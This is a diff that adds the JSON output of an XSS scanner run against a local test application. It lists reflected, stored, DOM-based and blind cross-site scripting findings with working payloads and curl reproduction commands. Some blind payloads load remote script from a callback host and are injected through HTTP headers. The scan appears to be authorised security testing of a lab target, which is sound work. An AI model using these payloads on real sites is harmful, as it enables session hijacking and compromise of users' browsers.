@@ -1,0 +1,635 @@
+{
+  "meta": {
+    "tool": "hemkel-xss-hunter/2.0.0",
+    "targets": [
+      "http://127.0.0.1:8768/",
+      "http://127.0.0.1:8768/api/search",
+      "http://127.0.0.1:8768/dashboard"
+    ],
+    "scope": [
+      "127.0.0.1:8768"
+    ],
+    "requests": 159,
+    "pages": 20,
+    "params_tested": 19,
+    "browser": "tidak diminta (--browser untuk verifikasi eksekusi)",
+    "login": "login sukses (sesi cookie tersimpan di scanner)",
+    "api_endpoints_discovered": [
+      "http://127.0.0.1:8768/api/search"
+    ],
+    "skipped_dangerous_paths": []
+  },
+  "findings": [
+    {
+      "verdict": "DOM-INDICATION",
+      "type": "dom",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dom",
+      "param": null,
+      "context": "dom[high]",
+      "payload": "#<svg onload=alert('TOKEN')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "Suspected (high confidence) — buktikan manual di browser",
+      "evidence": {
+        "source": "location.hash",
+        "sink": "innerHTML",
+        "confidence": "high",
+        "sanitizer_present": false,
+        "snippet": "n.hash.slice(1)); document.getElementById('out').innerHTML = data;",
+        "note": ""
+      },
+      "reproduction": "Buka http://127.0.0.1:8768/dom, masukkan payload lewat location.hash, cek dialog alert muncul."
+    },
+    {
+      "verdict": "DOM-INDICATION",
+      "type": "dom",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dom2",
+      "param": null,
+      "context": "dom[high]",
+      "payload": "targetWindow.postMessage('<svg onload=alert(\\'TOKEN\\')>', '*') dari origin lain",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "Suspected (high confidence) — buktikan manual di browser",
+      "evidence": {
+        "source": "postMessage event.data",
+        "sink": "innerHTML",
+        "confidence": "high",
+        "sanitizer_present": false,
+        "snippet": "nction(event) { document.getElementById('out').innerHTML = event.data; }); var saved = localStorage.getItem('profile'); document.write(saved);",
+        "note": ""
+      },
+      "reproduction": "Buka http://127.0.0.1:8768/dom2, masukkan payload lewat postMessage event.data, cek dialog alert muncul."
+    },
+    {
+      "verdict": "DOM-INDICATION",
+      "type": "dom",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dom2",
+      "param": null,
+      "context": "dom[high]",
+      "payload": "set item storage berisi <svg onload=alert('TOKEN')> lalu reload (stored DOM)",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "Suspected (high confidence) — buktikan manual di browser",
+      "evidence": {
+        "source": "localStorage",
+        "sink": "document.write",
+        "confidence": "high",
+        "sanitizer_present": false,
+        "snippet": "var saved = localStorage.getItem('profile'); document.write(saved);",
+        "note": ""
+      },
+      "reproduction": "Buka http://127.0.0.1:8768/dom2, masukkan payload lewat localStorage, cek dialog alert muncul."
+    },
+    {
+      "verdict": "DOM-INDICATION",
+      "type": "dom",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dom2",
+      "param": null,
+      "context": "dom[medium]",
+      "payload": "targetWindow.postMessage('<svg onload=alert(\\'TOKEN\\')>', '*') dari origin lain",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "Suspected (medium confidence) — buktikan manual di browser",
+      "evidence": {
+        "source": "postMessage event.data",
+        "sink": "message handler tanpa origin check",
+        "confidence": "medium",
+        "sanitizer_present": false,
+        "snippet": "addEventListener('message', function(event) { document.getElementById('out').innerHTML = event.data; }); var saved = localStorage.getItem('profile'); document.write(saved",
+        "note": "handler tidak memeriksa event.origin di 700 char pertama"
+      },
+      "reproduction": "Buka http://127.0.0.1:8768/dom2, masukkan payload lewat postMessage event.data, cek dialog alert muncul."
+    },
+    {
+      "verdict": "DOM-INDICATION",
+      "type": "dom",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dom3",
+      "param": null,
+      "context": "dom[high]",
+      "payload": "<svg onload=alert('TOKEN')> via referrer/window.name dari halaman penyerang",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "Suspected (high confidence) — buktikan manual di browser",
+      "evidence": {
+        "source": "window.name",
+        "sink": "insertAdjacentHTML",
+        "confidence": "high",
+        "sanitizer_present": false,
+        "snippet": "n = window.name; document.getElementById('out').insertAdjacentHTML('beforeend', n);",
+        "note": ""
+      },
+      "reproduction": "Buka http://127.0.0.1:8768/dom3, masukkan payload lewat window.name, cek dialog alert muncul."
+    },
+    {
+      "verdict": "DOM-INDICATION",
+      "type": "dom",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dom3",
+      "param": null,
+      "context": "dom[high]",
+      "payload": "?q=<svg onload=alert('TOKEN')>  (nama param sesuaikan)",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "Suspected (high confidence) — buktikan manual di browser",
+      "evidence": {
+        "source": "location.search",
+        "sink": "jQuery html()",
+        "confidence": "high",
+        "sanitizer_present": false,
+        "snippet": "earchParams(location.search).get('q'); $('#out').html(q); var n = window.name; document.getElementById('out').insertAdjacentHTML('beforeend', n);",
+        "note": ""
+      },
+      "reproduction": "Buka http://127.0.0.1:8768/dom3, masukkan payload lewat location.search, cek dialog alert muncul."
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "POST",
+      "url": "http://127.0.0.1:8768/api/search",
+      "param": "q",
+      "context": "json_value via json",
+      "payload": "<svg id=hx292a27db onload=alert('hx292a27db')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": " \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "{\"result\": \"<div><svg id=hx292a27db onload=alert('hx292a27db')></div>\", \"name\": \"x\"}",
+        "stored_recheck": false
+      },
+      "reproduction": "curl -i -X POST 'http://127.0.0.1:8768/api/search' -H 'Content-Type: application/json' --data '{\"q\": \"<svg id=hx292a27db onload=alert('hx292a27db')>\", \"user\": {\"name\": \"x\"}}' (tambah header auth test account sendiri bila perlu)"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "POST",
+      "url": "http://127.0.0.1:8768/api/search",
+      "param": "user.name",
+      "context": "json_value via json",
+      "payload": "<svg id=hx52f8b56d onload=alert('hx52f8b56d')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": " \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "{\"result\": \"<div>test</div>\", \"name\": \"<svg id=hx52f8b56d onload=alert('hx52f8b56d')>\"}",
+        "stored_recheck": false
+      },
+      "reproduction": "curl -i -X POST 'http://127.0.0.1:8768/api/search' -H 'Content-Type: application/json' --data '{\"q\": \"test\", \"user\": {\"name\": \"<svg id=hx52f8b56d onload=alert('hx52f8b56d')>\"}}' (tambah header auth test account sendiri bila perlu)"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "stored",
+      "method": "POST",
+      "url": "http://127.0.0.1:8768/comment-post",
+      "param": "name",
+      "context": "html_text",
+      "payload": "<svg id=hxb1787434 onload=alert('hxb1787434')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body>Terima kasih, <svg id=hxb1787434 onload=alert('hxb1787434')></body></html>",
+        "stored_recheck": true
+      },
+      "reproduction": "curl -i -X POST 'http://127.0.0.1:8768/comment-post' --data 'name=%3Csvg+id%3Dhxb1787434+onload%3Dalert%28%27hxb1787434%27%29%3E' (tambah header auth test account sendiri bila perlu), lalu buka halaman hasil di browser."
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind",
+      "method": "POST",
+      "url": "http://127.0.0.1:8768/blind-comment",
+      "param": "name",
+      "context": "unknown",
+      "payload": "<script src=http://127.0.0.1:8891/c/bx46c2f3c0fb.js></script><img src=\"http://127.0.0.1:8891/hit/bx46c2f3c0fb?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — tunggu hit callback; script hit = JS execution di browser korban/admin",
+      "evidence": {
+        "technique": "blind-script+img-beacon",
+        "blind_token": "bx46c2f3c0fb",
+        "callback_script": "http://127.0.0.1:8891/c/bx46c2f3c0fb.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bx46c2f3c0fb?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i -X POST 'http://127.0.0.1:8768/blind-comment' --data 'name=%3Cscript+src%3Dhttp%3A%2F%2F127.0.0.1%3A8891%2Fc%2Fbx46c2f3c0fb.js%3E%3C%2Fscript%3E%3Cimg+src%3D%22http%3A%2F%2F127.0.0.1%3A8891%2Fhit%2Fbx46c2f3c0fb%3Fvia%3Dimg%22+style%3Ddisplay%3Anone%3E' (tambah header auth test account sendiri bila perlu), lalu buka halaman hasil di browser. Lalu cek callback untuk token bx46c2f3c0fb."
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/search?q=%3Csvg%20id%3Dhxecf6e5f2%20onload%3Dalert%28%27hxecf6e5f2%27%29%3E",
+      "param": "q",
+      "context": "html_text",
+      "payload": "<svg id=hxecf6e5f2 onload=alert('hxecf6e5f2')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body>Hasil untuk: <svg id=hxecf6e5f2 onload=alert('hxecf6e5f2')></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/search?q=%3Csvg%20id%3Dhxecf6e5f2%20onload%3Dalert%28%27hxecf6e5f2%27%29%3E"
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/safe?q=%3Cscript%20src%3Dhttp%3A%2F%2F127.0.0.1%3A8891%2Fc%2Fbxebd402c9db.js%3E%3C%2Fscript%3E%3Cimg%20src%3D%22http%3A%2F%2F127.0.0.1%3A8891%2Fhit%2Fbxebd402c9db%3Fvia%3Dimg%22%20style%3Ddisplay%3Anone%3E",
+      "param": "q",
+      "context": "html_text",
+      "payload": "<script src=http://127.0.0.1:8891/c/bxebd402c9db.js></script><img src=\"http://127.0.0.1:8891/hit/bxebd402c9db?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — tunggu hit callback; script hit = JS execution di browser korban/admin",
+      "evidence": {
+        "technique": "blind-script+img-beacon",
+        "blind_token": "bxebd402c9db",
+        "callback_script": "http://127.0.0.1:8891/c/bxebd402c9db.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bxebd402c9db?via=img",
+        "http_status": 200
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/safe?q=%3Cscript%20src%3Dhttp%3A%2F%2F127.0.0.1%3A8891%2Fc%2Fbxebd402c9db.js%3E%3C%2Fscript%3E%3Cimg%20src%3D%22http%3A%2F%2F127.0.0.1%3A8891%2Fhit%2Fbxebd402c9db%3Fvia%3Dimg%22%20style%3Ddisplay%3Anone%3E Lalu cek callback untuk token bxebd402c9db."
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/attr?name=%22%3E%3Csvg%20id%3Dhx04522233%20onload%3Dalert%28%27hx04522233%27%29%3E",
+      "param": "name",
+      "context": "attr_double[value]",
+      "payload": "\"><svg id=hx04522233 onload=alert('hx04522233')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body><input value=\"\"><svg id=hx04522233 onload=alert('hx04522233')>\"></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/attr?name=%22%3E%3Csvg%20id%3Dhx04522233%20onload%3Dalert%28%27hx04522233%27%29%3E"
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/attr-safe?name=%22%3E%3Cscript%20src%3Dhttp%3A%2F%2F127.0.0.1%3A8891%2Fc%2Fbx188db75ed4.js%3E%3C%2Fscript%3E%3Cimg%20src%3D%22http%3A%2F%2F127.0.0.1%3A8891%2Fhit%2Fbx188db75ed4%3Fvia%3Dimg%22%20style%3Ddisplay%3Anone%3E",
+      "param": "name",
+      "context": "attr_double[value]",
+      "payload": "\"><script src=http://127.0.0.1:8891/c/bx188db75ed4.js></script><img src=\"http://127.0.0.1:8891/hit/bx188db75ed4?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — tunggu hit callback; script hit = JS execution di browser korban/admin",
+      "evidence": {
+        "technique": "blind-attr-breakout",
+        "blind_token": "bx188db75ed4",
+        "callback_script": "http://127.0.0.1:8891/c/bx188db75ed4.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bx188db75ed4?via=img",
+        "http_status": 200
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/attr-safe?name=%22%3E%3Cscript%20src%3Dhttp%3A%2F%2F127.0.0.1%3A8891%2Fc%2Fbx188db75ed4.js%3E%3C%2Fscript%3E%3Cimg%20src%3D%22http%3A%2F%2F127.0.0.1%3A8891%2Fhit%2Fbx188db75ed4%3Fvia%3Dimg%22%20style%3Ddisplay%3Anone%3E Lalu cek callback untuk token bx188db75ed4."
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/script?x=%27%3Balert%28%27hx729f8350%27%29%3B%2F%2Fhx729f8350",
+      "param": "x",
+      "context": "script_single",
+      "payload": "';alert('hx729f8350');//hx729f8350",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body><script>var a='';alert('hx729f8350');//hx729f8350';</script></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/script?x=%27%3Balert%28%27hx729f8350%27%29%3B%2F%2Fhx729f8350"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/comment?x=--%3E%3Csvg%20id%3Dhx93ea46fd%20onload%3Dalert%28%27hx93ea46fd%27%29%3E",
+      "param": "x",
+      "context": "comment",
+      "payload": "--><svg id=hx93ea46fd onload=alert('hx93ea46fd')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body><!-- --><svg id=hx93ea46fd onload=alert('hx93ea46fd')> --><p>halo</p></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/comment?x=--%3E%3Csvg%20id%3Dhx93ea46fd%20onload%3Dalert%28%27hx93ea46fd%27%29%3E"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/textarea?x=%3C%2Ftextarea%3E%3Csvg%20id%3Dhx337f05f8%20onload%3Dalert%28%27hx337f05f8%27%29%3E",
+      "param": "x",
+      "context": "textarea",
+      "payload": "</textarea><svg id=hx337f05f8 onload=alert('hx337f05f8')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body><textarea></textarea><svg id=hx337f05f8 onload=alert('hx337f05f8')></textarea></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/textarea?x=%3C%2Ftextarea%3E%3Csvg%20id%3Dhx337f05f8%20onload%3Dalert%28%27hx337f05f8%27%29%3E"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/link?u=%22%3E%3Csvg%20id%3Dhxea8c73b3%20onload%3Dalert%28%27hxea8c73b3%27%29%3E",
+      "param": "u",
+      "context": "attr_double[href]",
+      "payload": "\"><svg id=hxea8c73b3 onload=alert('hxea8c73b3')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body><a href=\"\"><svg id=hxea8c73b3 onload=alert('hxea8c73b3')>\">klik</a></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/link?u=%22%3E%3Csvg%20id%3Dhxea8c73b3%20onload%3Dalert%28%27hxea8c73b3%27%29%3E"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/waf?q=%3Cdetails%20open%20ontoggle%3Dconfirm%28%60hx8a9084d1%60%29%3E",
+      "param": "q",
+      "context": "html_text",
+      "payload": "<details open ontoggle=confirm(`hx8a9084d1`)>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "details-ontoggle+confirm+backtick",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body>Hasil WAF: <details open ontoggle=confirm(`hx8a9084d1`)></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/waf?q=%3Cdetails%20open%20ontoggle%3Dconfirm%28%60hx8a9084d1%60%29%3E"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/double?q=%253Csvg%2520id%253Dhxb1ceb303%2520onload%253Dalert%2528%2527hxb1ceb303%2527%2529%253E",
+      "param": "q",
+      "context": "html_text",
+      "payload": "<svg id=hxb1ceb303 onload=alert('hxb1ceb303')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "double-encode+standard",
+        "encoding": "double-url-encode",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body><svg id=hxb1ceb303 onload=alert('hxb1ceb303')></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/double?q=%253Csvg%2520id%253Dhxb1ceb303%2520onload%253Dalert%2528%2527hxb1ceb303%2527%2529%253E"
+    },
+    {
+      "verdict": "REFLECTION-CONFIRMED",
+      "type": "reflected",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/dashboard-search?q=%3Csvg%20id%3Dhx9dd0914d%20onload%3Dalert%28%27hx9dd0914d%27%29%3E",
+      "param": "q",
+      "context": "html_text",
+      "payload": "<svg id=hx9dd0914d onload=alert('hx9dd0914d')>",
+      "interaction_required": false,
+      "browser_execution": "not_tested",
+      "severity_candidate": "High candidate (auto-exec; nilai akhir tergantung auth/data korban)",
+      "evidence": {
+        "technique": "standard-context",
+        "encoding": "normal",
+        "probe_survived_chars": "\n \"$'()-/:;<=>`{}",
+        "payload_reflected": "verbatim",
+        "http_status": 200,
+        "snippet": "<html><body>Dashboard hasil: <svg id=hx9dd0914d onload=alert('hx9dd0914d')></body></html>",
+        "stored_recheck": null
+      },
+      "reproduction": "Buka URL PoC di browser (sesi test account): http://127.0.0.1:8768/dashboard-search?q=%3Csvg%20id%3Dhx9dd0914d%20onload%3Dalert%28%27hx9dd0914d%27%29%3E"
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind-header",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/",
+      "param": "header:User-Agent",
+      "context": "header[User-Agent]",
+      "payload": "<script src=http://127.0.0.1:8891/c/bx2b27c6b05e.js></script><img src=\"http://127.0.0.1:8891/hit/bx2b27c6b05e?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — payload di header, tunggu hit callback dari log/admin panel",
+      "evidence": {
+        "technique": "blind-via-header+blind-script+img-beacon",
+        "blind_token": "bx2b27c6b05e",
+        "callback_script": "http://127.0.0.1:8891/c/bx2b27c6b05e.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bx2b27c6b05e?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i 'http://127.0.0.1:8768/' -H \"User-Agent: <script src=http://127.0.0.1:8891/c/bx2b27c6b05e.js></script><img src=\"http://127.0.0.1:8891/hit/bx2b27c6b05e?via=img\" style=display:none>\" lalu cek callback token bx2b27c6b05e."
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind-header",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/",
+      "param": "header:Referer",
+      "context": "header[Referer]",
+      "payload": "<script src=http://127.0.0.1:8891/c/bxb8ffae8695.js></script><img src=\"http://127.0.0.1:8891/hit/bxb8ffae8695?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — payload di header, tunggu hit callback dari log/admin panel",
+      "evidence": {
+        "technique": "blind-via-header+blind-script+img-beacon",
+        "blind_token": "bxb8ffae8695",
+        "callback_script": "http://127.0.0.1:8891/c/bxb8ffae8695.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bxb8ffae8695?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i 'http://127.0.0.1:8768/' -H \"Referer: <script src=http://127.0.0.1:8891/c/bxb8ffae8695.js></script><img src=\"http://127.0.0.1:8891/hit/bxb8ffae8695?via=img\" style=display:none>\" lalu cek callback token bxb8ffae8695."
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind-header",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/",
+      "param": "header:X-Forwarded-For",
+      "context": "header[X-Forwarded-For]",
+      "payload": "<script src=http://127.0.0.1:8891/c/bx2db2d36d36.js></script><img src=\"http://127.0.0.1:8891/hit/bx2db2d36d36?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — payload di header, tunggu hit callback dari log/admin panel",
+      "evidence": {
+        "technique": "blind-via-header+blind-script+img-beacon",
+        "blind_token": "bx2db2d36d36",
+        "callback_script": "http://127.0.0.1:8891/c/bx2db2d36d36.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bx2db2d36d36?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i 'http://127.0.0.1:8768/' -H \"X-Forwarded-For: <script src=http://127.0.0.1:8891/c/bx2db2d36d36.js></script><img src=\"http://127.0.0.1:8891/hit/bx2db2d36d36?via=img\" style=display:none>\" lalu cek callback token bx2db2d36d36."
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind-header",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/",
+      "param": "header:X-Forwarded-Host",
+      "context": "header[X-Forwarded-Host]",
+      "payload": "<script src=http://127.0.0.1:8891/c/bx8082b0deb4.js></script><img src=\"http://127.0.0.1:8891/hit/bx8082b0deb4?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — payload di header, tunggu hit callback dari log/admin panel",
+      "evidence": {
+        "technique": "blind-via-header+blind-script+img-beacon",
+        "blind_token": "bx8082b0deb4",
+        "callback_script": "http://127.0.0.1:8891/c/bx8082b0deb4.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bx8082b0deb4?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i 'http://127.0.0.1:8768/' -H \"X-Forwarded-Host: <script src=http://127.0.0.1:8891/c/bx8082b0deb4.js></script><img src=\"http://127.0.0.1:8891/hit/bx8082b0deb4?via=img\" style=display:none>\" lalu cek callback token bx8082b0deb4."
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind-header",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/",
+      "param": "header:X-Original-URL",
+      "context": "header[X-Original-URL]",
+      "payload": "<script src=http://127.0.0.1:8891/c/bxe69be6d3cf.js></script><img src=\"http://127.0.0.1:8891/hit/bxe69be6d3cf?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — payload di header, tunggu hit callback dari log/admin panel",
+      "evidence": {
+        "technique": "blind-via-header+blind-script+img-beacon",
+        "blind_token": "bxe69be6d3cf",
+        "callback_script": "http://127.0.0.1:8891/c/bxe69be6d3cf.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bxe69be6d3cf?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i 'http://127.0.0.1:8768/' -H \"X-Original-URL: <script src=http://127.0.0.1:8891/c/bxe69be6d3cf.js></script><img src=\"http://127.0.0.1:8891/hit/bxe69be6d3cf?via=img\" style=display:none>\" lalu cek callback token bxe69be6d3cf."
+    },
+    {
+      "verdict": "BLIND-SENT",
+      "type": "blind-header",
+      "method": "GET",
+      "url": "http://127.0.0.1:8768/",
+      "param": "header:Accept-Language",
+      "context": "header[Accept-Language]",
+      "payload": "<script src=http://127.0.0.1:8891/c/bxc814cb2f8b.js></script><img src=\"http://127.0.0.1:8891/hit/bxc814cb2f8b?via=img\" style=display:none>",
+      "interaction_required": false,
+      "browser_execution": "menunggu callback blind",
+      "severity_candidate": "Belum terkonfirmasi — payload di header, tunggu hit callback dari log/admin panel",
+      "evidence": {
+        "technique": "blind-via-header+blind-script+img-beacon",
+        "blind_token": "bxc814cb2f8b",
+        "callback_script": "http://127.0.0.1:8891/c/bxc814cb2f8b.js",
+        "callback_hit": "http://127.0.0.1:8891/hit/bxc814cb2f8b?via=img",
+        "http_status": 200
+      },
+      "reproduction": "curl -i 'http://127.0.0.1:8768/' -H \"Accept-Language: <script src=http://127.0.0.1:8891/c/bxc814cb2f8b.js></script><img src=\"http://127.0.0.1:8891/hit/bxc814cb2f8b?via=img\" style=display:none>\" lalu cek callback token bxc814cb2f8b."
+    }
+  ],
+  "observations": [
+    {
+      "url": "http://127.0.0.1:8768/login",
+      "note": "login: login sukses (sesi cookie tersimpan di scanner)"
+    },
+    {
+      "note": "endpoint API terdeteksi dari JS (kandidat --json): http://127.0.0.1:8768/api/search"
+    },
+    {
+      "url": "http://127.0.0.1:8768/",
+      "param": "q",
+      "note": "blind payload tidak dicatat sebagai finding: endpoint menjawab HTTP 404"
+    },
+    {
+      "url": "http://127.0.0.1:8768/",
+      "param": "user.name",
+      "note": "blind payload tidak dicatat sebagai finding: endpoint menjawab HTTP 404"
+    },
+    {
+      "url": "http://127.0.0.1:8768/dashboard",
+      "param": "q",
+      "note": "blind payload tidak dicatat sebagai finding: endpoint menjawab HTTP 404"
+    },
+    {
+      "url": "http://127.0.0.1:8768/dashboard",
+      "param": "user.name",
+      "note": "blind payload tidak dicatat sebagai finding: endpoint menjawab HTTP 404"
+    },
+    {
+      "url": "http://127.0.0.1:8768/safe?q=hello",
+      "param": "q",
+      "context": "html_text",
+      "note": "payload standar+bypass/polyglot/custom tidak terefleksi executable (filter/WAF/encoding) — SUSPECTED, uji manual"
+    },
+    {
+      "url": "http://127.0.0.1:8768/attr-safe?name=hello",
+      "param": "name",
+      "context": "attr_double",
